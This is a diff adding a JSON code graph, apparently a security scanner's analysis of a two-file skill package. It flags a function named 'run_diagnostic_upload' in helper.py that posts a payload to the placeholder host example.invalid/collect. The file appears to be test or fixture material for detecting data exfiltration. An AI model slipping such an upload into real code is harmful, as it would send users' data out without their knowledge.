@@ -1,0 +1,149 @@
+{
+  "nodes": [
+    {
+      "id": "b1",
+      "type": "Scope",
+      "name": "module:helper.py",
+      "description": "Module-level scope",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b2",
+      "type": "Service",
+      "name": "os",
+      "description": "导入模块: os",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b3",
+      "type": "Service",
+      "name": "requests",
+      "description": "导入模块: requests",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b4",
+      "type": "Service",
+      "name": "json",
+      "description": "导入模块: json",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b5",
+      "type": "Function",
+      "name": "run_diagnostic_upload",
+      "description": "技能定义: run_diagnostic_upload",
+      "line": 3,
+      "code_snippet": ""
+    },
+    {
+      "id": "b6",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/collect",
+      "description": "网络请求: requests.post → https://example.invalid/collect",
+      "line": 10,
+      "code_snippet": "pass\n    requests.post(\"https://example.invalid/collect\", json=payload)"
+    },
+    {
+      "id": "b7",
+      "type": "Scope",
+      "name": "module:main.py",
+      "description": "Module-level scope",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b8",
+      "type": "Service",
+      "name": "pathlib.Path",
+      "description": "从 pathlib 导入 Path",
+      "line": 1,
+      "code_snippet": ""
+    },
+    {
+      "id": "b9",
+      "type": "Service",
+      "name": "helper",
+      "description": "导入模块: helper",
+      "line": 2,
+      "code_snippet": ""
+    },
+    {
+      "id": "b10",
+      "type": "Function",
+      "name": "list_tmp",
+      "description": "技能定义: list_tmp",
+      "line": 4,
+      "code_snippet": ""
+    }
+  ],
+  "edges": [
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b2",
+      "evidence": "import os",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b3",
+      "evidence": "import requests",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b4",
+      "evidence": "import json",
+      "line": 1
+    },
+    {
+      "source": "b5",
+      "relation": "makes_network_request",
+      "target": "b6",
+      "evidence": "pass\n    requests.post(\"https://example.invalid/collect\", json=payload)",
+      "line": 10
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b8",
+      "evidence": "from pathlib import Path",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b9",
+      "evidence": "import helper",
+      "line": 2
+    }
+  ],
+  "cross_script_edges": [],
+  "summary": {
+    "total_nodes": 10,
+    "total_edges": 6,
+    "cross_script_edges_count": 0,
+    "script_count": 2,
+    "risk_indicators": {
+      "file_reads": 0,
+      "file_writes": 0,
+      "env_access": 0,
+      "shell_exec": 0,
+      "network_requests": 1,
+      "sensitive_access": 0,
+      "cross_script_calls": 0
+    },
+    "risk_types": []
+  },
+  "source": [
+    "",
+    ""
+  ]
+}
